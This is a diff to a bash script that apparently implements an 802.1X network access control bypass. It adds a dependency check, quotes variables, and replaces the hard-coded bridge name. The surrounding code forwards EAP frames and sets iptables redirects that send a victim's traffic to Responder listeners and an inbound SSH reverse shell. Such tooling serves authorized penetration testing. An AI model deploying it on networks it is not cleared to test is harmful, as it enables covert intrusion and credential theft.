@@ -63,10 +63,6 @@ OPTION_CONNECTION_SETUP_ONLY=0
 OPTION_INITIAL_SETUP_ONLY=0
 OPTION_RESET=0
 
-## Ports for tcpdump
-TCPDUMP_PORT_1=88
-TCPDUMP_PORT_2=445
-
 ## Ports for Responder
 PORT_UDP_NETBIOS_NS=137
 PORT_UDP_NETBIOS_DS=138
@@ -121,6 +117,25 @@ Version() {
 CheckRoot() {
     if [ "$EUID" -ne 0 ]; then
         echo -e "$WARN [ ! ] This script must be run as root.$TXTRST"
+        exit 1
+    fi
+}
+
+## Make sure every external tool we rely on is actually installed before we
+## start tearing down networking, so we fail early with a clear message
+## instead of half-way through with a cryptic "command not found".
+CheckDependencies() {
+    local missing=0
+    local tool
+    for tool in arptables ebtables iptables brctl macchanger tcpdump ethtool ifconfig arp route ip sysctl; do
+        if ! command -v "$tool" >/dev/null 2>&1; then
+            echo -e "$WARN [ ! ] Required tool not found: $tool$TXTRST"
+            missing=1
+        fi
+    done
+    if [ "$missing" -ne 0 ]; then
+        echo -e "$WARN [ ! ] Install the missing package(s) and try again. On Debian-like distros:$TXTRST"
+        echo -e "$WARN [ ! ]   apt-get install bridge-utils ethtool macchanger arptables ebtables iptables net-tools tcpdump$TXTRST"
         exit 1
     fi
 }
@@ -259,11 +274,11 @@ InitialSetup() {
     brctl addif $BRINT $SWINT # add switch side to bridge
 
     # Disable STP for the bridge in order to avoid leaking the bridge's MAC
-    ip link set dev br0 type bridge stp_state 0
-    ip link set dev br0 type bridge forward_delay 0
+    ip link set dev "$BRINT" type bridge stp_state 0
+    ip link set dev "$BRINT" type bridge forward_delay 0
 
     # Forward EAP packets (bit 3 = 8) & LLDP packets (bit 14 = 16384)
-    echo 16392 > /sys/class/net/br0/bridge/group_fwd_mask # forward EAP packets
+    echo 16392 > "/sys/class/net/$BRINT/bridge/group_fwd_mask" # forward EAP packets
 
     # Ensuring br_netfilter is available for bridge iptables support
     if [ ! -d /proc/sys/net/bridge ]; then
@@ -455,7 +470,7 @@ ConnectionSetup() {
             echo -e "$INFO [ * ] Setting up SSH reverse shell inbound on $COMIP:$DPORT_SSH and start OpenSSH daemon $TXTRST"
             echo
         fi
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $DPORT_SSH -j DNAT --to $BRIP:$PORT_SSH
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $DPORT_SSH -j DNAT --to $BRIP:$PORT_SSH
     fi
 
     if [ "$OPTION_RESPONDER" -eq 1 ]; then
@@ -466,24 +481,24 @@ ConnectionSetup() {
             echo
         fi
 
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p udp --dport $PORT_UDP_NETBIOS_NS -j DNAT --to $BRIP:$PORT_UDP_NETBIOS_NS
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p udp --dport $PORT_UDP_NETBIOS_DS -j DNAT --to $BRIP:$PORT_UDP_NETBIOS_DS
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p udp --dport $PORT_UDP_DNS -j DNAT --to $BRIP:$PORT_UDP_DNS
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p udp --dport $PORT_UDP_LDAP -j DNAT --to $BRIP:$PORT_UDP_LDAP
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_LDAP -j DNAT --to $BRIP:$PORT_TCP_LDAP
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_SQL -j DNAT --to $BRIP:$PORT_TCP_SQL
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p udp --dport $PORT_UDP_SQL -j DNAT --to $BRIP:$PORT_UDP_SQL
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_HTTP -j DNAT --to $BRIP:$PORT_TCP_HTTP
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_HTTPS -j DNAT --to $BRIP:$PORT_TCP_HTTPS
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_SMB -j DNAT --to $BRIP:$PORT_TCP_SMB
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_NETBIOS_SS -j DNAT --to $BRIP:$PORT_TCP_NETBIOS_SS
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_FTP -j DNAT --to $BRIP:$PORT_TCP_FTP
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_SMTP1 -j DNAT --to $BRIP:$PORT_TCP_SMTP1
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_SMTP2 -j DNAT --to $BRIP:$PORT_TCP_SMTP2
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_POP3 -j DNAT --to $BRIP:$PORT_TCP_POP3
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_IMAP -j DNAT --to $BRIP:$PORT_TCP_IMAP
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p tcp --dport $PORT_TCP_PROXY -j DNAT --to $BRIP:$PORT_TCP_PROXY
-        $CMD_IPTABLES -t nat -A PREROUTING -i br0 -d $COMIP -p udp --dport $PORT_UDP_MULTICAST -j DNAT --to $BRIP:$PORT_UDP_MULTICAST
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p udp --dport $PORT_UDP_NETBIOS_NS -j DNAT --to $BRIP:$PORT_UDP_NETBIOS_NS
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p udp --dport $PORT_UDP_NETBIOS_DS -j DNAT --to $BRIP:$PORT_UDP_NETBIOS_DS
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p udp --dport $PORT_UDP_DNS -j DNAT --to $BRIP:$PORT_UDP_DNS
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p udp --dport $PORT_UDP_LDAP -j DNAT --to $BRIP:$PORT_UDP_LDAP
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_LDAP -j DNAT --to $BRIP:$PORT_TCP_LDAP
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_SQL -j DNAT --to $BRIP:$PORT_TCP_SQL
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p udp --dport $PORT_UDP_SQL -j DNAT --to $BRIP:$PORT_UDP_SQL
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_HTTP -j DNAT --to $BRIP:$PORT_TCP_HTTP
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_HTTPS -j DNAT --to $BRIP:$PORT_TCP_HTTPS
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_SMB -j DNAT --to $BRIP:$PORT_TCP_SMB
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_NETBIOS_SS -j DNAT --to $BRIP:$PORT_TCP_NETBIOS_SS
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_FTP -j DNAT --to $BRIP:$PORT_TCP_FTP
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_SMTP1 -j DNAT --to $BRIP:$PORT_TCP_SMTP1
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_SMTP2 -j DNAT --to $BRIP:$PORT_TCP_SMTP2
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_POP3 -j DNAT --to $BRIP:$PORT_TCP_POP3
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_IMAP -j DNAT --to $BRIP:$PORT_TCP_IMAP
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p tcp --dport $PORT_TCP_PROXY -j DNAT --to $BRIP:$PORT_TCP_PROXY
+        $CMD_IPTABLES -t nat -A PREROUTING -i $BRINT -d $COMIP -p udp --dport $PORT_UDP_MULTICAST -j DNAT --to $BRIP:$PORT_UDP_MULTICAST
     fi
 
     ## Setting up Layer 3 rewrite rules to allow to communicate with COMP (legitimate supplicant)
@@ -567,13 +582,18 @@ Reset() {
 }
 
 ## Main
-CheckParams $@
+CheckParams "$@"
 CheckRoot
 
+## Reset only tears configuration down, so allow it to run even if some of the
+## capture-time tools are missing; checking dependencies here would needlessly
+## block cleanup.
 if [ "$OPTION_RESET" -eq 1 ]; then
     Reset
     exit 0
 fi
+
+CheckDependencies
 
 if [ "$OPTION_INITIAL_SETUP_ONLY" -eq 1 ]; then
     InitialSetup
